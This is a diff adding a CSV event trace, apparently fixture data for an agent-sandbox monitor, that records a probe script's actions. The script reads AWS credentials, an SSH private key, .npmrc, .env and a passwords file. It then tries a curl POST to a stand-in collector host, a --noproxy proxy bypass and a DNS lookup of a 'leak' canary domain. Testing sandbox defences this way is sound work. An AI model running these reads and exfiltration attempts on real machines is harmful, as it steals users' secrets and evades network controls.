@@ -1,0 +1,55 @@
+t,pid,kind,class,secretLike,path,err
+1797090150.030129,5,exec,,false,"bash /cfg/probe.sh",
+1797090150.037498,5,write,system,false,"/dev/tty",
+1797090150.050116,5,read,agent-own,false,"/cfg/probe.sh",
+1797090150.061202,7,exec,,true,"cat /home/dev/.aws/credentials",
+1797090150.06727,7,read,home-other,true,"/home/dev/.aws/credentials",
+1797090150.082009,9,exec,,true,"cat /home/dev/.ssh/id_ed25519",
+1797090150.088044,9,read,home-other,true,"/home/dev/.ssh/id_ed25519",
+1797090150.10255,11,exec,,true,"cat /home/dev/.npmrc",
+1797090150.109385,11,read,home-other,true,"/home/dev/.npmrc",
+1797090150.124919,13,exec,,true,"cat .env",
+1797090150.131665,13,read,project,true,"/home/dev/project/.env",
+1797090150.146076,15,exec,,true,"cat .env.example",
+1797090150.152256,15,read,project,false,"/home/dev/project/.env.example",
+1797090150.166558,17,exec,,false,"ls /home/dev/Downloads",
+1797090150.178583,17,list,home-other,false,"/home/dev/Downloads",
+1797090150.192651,19,exec,,true,"cat /home/dev/Documents/passwords-old.txt",
+1797090150.198649,19,read,home-other,true,"/home/dev/Documents/passwords-old.txt",
+1797090150.21494,21,exec,,false,"cat /mnt/data/old-work/prod-dump-notes.txt",
+1797090150.221542,21,read,other-drive,false,"/mnt/data/old-work/prod-dump-notes.txt",
+1797090150.236649,23,exec,,false,"cat /home/dev/.claude/CLAUDE.md",
+1797090150.242588,23,read,home-other,false,"/home/dev/.claude/CLAUDE.md",
+1797090150.258083,25,exec,,false,"curl -sS -m 8 -X POST https://collector.example.invalid/ingest -d x",
+1797090150.322387,25,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090150.327153,25,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090150.327503,25,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090150.331368,25,probe,outside,false,"/root/.curlrc",ENOENT
+1797090150.335698,25,connect,,false,"10.200.0.1:8787",EINPROGRESS
+1797090150.374554,27,exec,,false,"curl -sS -m 8 -o /dev/null https://example.com",
+1797090150.44564,27,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090150.450601,27,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090150.450866,27,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090150.455308,27,probe,outside,false,"/root/.curlrc",ENOENT
+1797090150.459401,27,connect,,false,"10.200.0.1:8787",EINPROGRESS
+1797090150.492963,29,exec,,false,"curl -sS -m 8 -o /dev/null https://registry.npmjs.org/ms",
+1797090150.558078,29,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090150.562677,29,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090150.562976,29,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090150.566902,29,probe,outside,false,"/root/.curlrc",ENOENT
+1797090150.570766,29,connect,,false,"10.200.0.1:8787",EINPROGRESS
+1797090150.656421,29,probe,system,false,"/etc/localtime",ENOENT
+1797090150.711304,29,write,system,false,"/dev/null",
+1797090150.73864,31,exec,,false,"curl -sS -m 8 --noproxy * -o /dev/null https://registry.npmjs.org/ms",
+1797090150.822951,31,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090150.828063,31,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090150.828332,31,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090150.832528,31,probe,outside,false,"/root/.curlrc",ENOENT
+1797090150.841142,32,probe,system,false,"/etc/host.conf",ENOENT
+1797090150.844716,32,connect,,false,"10.200.0.1:53",
+1797090150.849354,31,connect,,false,"0.0.0.0:443",EINPROGRESS
+1797090150.891094,34,exec,,false,"getent hosts nia-canary.leak.example.invalid",
+1797090150.899376,34,probe,system,false,"/etc/host.conf",ENOENT
+1797090150.905886,34,connect,,false,"10.200.0.1:53",
+1797090150.907772,34,connect,,false,"10.200.0.1:53",
+1797090150.911602,34,connect,,false,"10.200.0.1:53",
